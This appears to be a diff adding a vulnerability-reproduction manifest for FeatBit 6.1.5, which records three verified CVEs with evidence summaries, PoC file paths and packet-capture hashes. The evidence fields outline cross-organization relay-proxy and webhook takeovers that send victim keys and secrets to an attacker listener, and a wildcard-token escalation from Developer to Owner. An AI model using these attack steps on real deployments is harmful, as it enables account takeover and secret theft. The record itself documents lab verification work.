@@ -1,0 +1,70 @@
+{
+  "schema": 1,
+  "software": "FeatBit",
+  "version": "6.1.5",
+  "image": {
+    "tag": "featbit:6.1.5",
+    "digest": "sha256:0fa04cd7b59213181cadf1d6d744f9dd23e8de4f5acf9cbd356f3725621012d2",
+    "role": "repro",
+    "tar_sha256": "485bd623f88d144884eb04b469875d434077909a88bf098824f2d7cdc5dbf36a",
+    "tar_bytes": 547227648,
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 2309254504,
+      "after_bytes": 539398749,
+      "methods": [
+        "multi-stage-build",
+        "drop-sdk-build-stage",
+        "prune-non-linux-runtimes",
+        "apt-no-install-recommends-same-layer-clean",
+        "drop-docs-man-locale"
+      ],
+      "verified_digest": "sha256:0fa04cd7b59213181cadf1d6d744f9dd23e8de4f5acf9cbd356f3725621012d2"
+    }
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-162659",
+      "verdict": "PASS",
+      "evidence": "attacker(org playground) PUT /relay-proxies/01a2cbdc-176c-7540-87d4-ceae1513b419 HTTP 200 -> victim list shows name pwned-rv-3a3bf19749fc847fe1331c4f; sync?host=http://172.17.0.1:19162 HTTP 200 delivered POST /api/public/proxy/bootstrap with Authorization=rp-Nzg0ODI... (victim rp key) and 3 victim env secret values + flag victim-flag-rv-3a3bf19749fc847fe1331c4f + segment victim-seg-rv-3a3bf19749fc847fe1331c4f; controls: own-org list empty, victim-org header 403, random id 404, unauth 401",
+      "verified_on": "sha256:0fa04cd7b59213181cadf1d6d744f9dd23e8de4f5acf9cbd356f3725621012d2",
+      "poc": "poc/cve-2026-162659.py",
+      "pcap": "evidence/CVE-2026-162659.pcap",
+      "pcap_sha256": "2283c7fa92173aed6a25b23fcf43ada353a632a2236e161374bda3567a584d09",
+      "pcap_packets": 259,
+      "verified_at": "2026-12-31T11:28:50Z",
+      "nonce": "RV-3a3bf19749fc847fe1331c4f",
+      "title": "CVE-2026-162659 —— FeatBit 6.1.5 跨组织接管 Relay Proxy 并窃取环境密钥",
+      "report": "REPORT-CVE-2026-162659.md"
+    },
+    {
+      "id": "CVE-2026-162658",
+      "verdict": "PASS",
+      "evidence": "attacker(org playground) PUT /webhooks/01a2cbdd-4aa4-7f6c-96b7-ef03b0b2cdc9 HTTP 200 rewrote victim webhook to http://172.17.0.1:19162/attacker-hook-rv-31243003388afd916c599098 + attacker secret; victim flag victim-wh-flag-rv-31243003388afd916c599098 delivered to attacker listener (X-FeatBit-Signature-256=HMAC(attacker secret), payload has flag+org nonce RV-31243003388afd916c599098); attacker GET deliveries read payload; attacker DELETE removed victim webhook (victim list empty); controls: own-org list empty, victim-org header 403, random id empty, unauth 401",
+      "verified_on": "sha256:0fa04cd7b59213181cadf1d6d744f9dd23e8de4f5acf9cbd356f3725621012d2",
+      "verified_at": "2026-12-31T11:30:56Z",
+      "nonce": "RV-31243003388afd916c599098",
+      "poc": "poc/cve-2026-162658.py",
+      "pcap": "evidence/CVE-2026-162658.pcap",
+      "pcap_sha256": "28b75443dfcad654486df76487fd21439b741a6654c9efea8868a8388524295f",
+      "pcap_packets": 237,
+      "title": "CVE-2026-162658 —— FeatBit 6.1.5 跨组织 Webhook 接管与投递记录读取",
+      "discovered_from": "CVE-2026-162659",
+      "report": "REPORT-CVE-2026-162658.md"
+    },
+    {
+      "id": "CVE-2026-162530",
+      "verdict": "PASS",
+      "evidence": "Developer dev-rva02e7e3235-eed52e@example.com (default Developer policy) POST /api/v1/access-tokens with permissions [{resourceType:*,effect:allow,actions:[*],resources:[*]}] HTTP 200 -> service token api-NTk2OT...; with Authorization: api-... GET /api/v1/members HTTP 200 (Developer JWT 403), POST /api/v1/policies HTTP 200, PUT /members/01a2cbee-8f12-7ac3-b5c9-ad1ef2d2adeb/add-policy/98881f6a-5c6c-4277-bcf7-fda94c538785 HTTP 200 -> same Developer JWT GET /api/v1/members 403->200 and POST /api/v1/projects 403->200, policies contain owner; wildcard token also POST /api/v1/members/add new Owner pwnowner-rva02e7e3235-eed52e@example.com -> login ok; controls: Developer JWT IAM/policy/project 403, Developer-equivalent service token 403, unauth 401; nonce tag rva02e7e3235",
+      "title": "CVE-2026-162530 —— FeatBit 6.1.5 Developer 通过通配策略服务令牌提权 Owner",
+      "verified_on": "sha256:0fa04cd7b59213181cadf1d6d744f9dd23e8de4f5acf9cbd356f3725621012d2",
+      "verified_at": "2026-12-31T11:49:53Z",
+      "nonce": "RV-a02e7e3235e358ecb05d452f",
+      "poc": "poc/cve-2026-162530.py",
+      "report": "REPORT-CVE-2026-162530.md",
+      "pcap": "evidence/CVE-2026-162530.pcap",
+      "pcap_sha256": "de041ef6365d1f86927a00bb065be7be63a9c9c8f5fffce63e586eb0d86fd0de",
+      "pcap_packets": 332
+    }
+  ]
+}
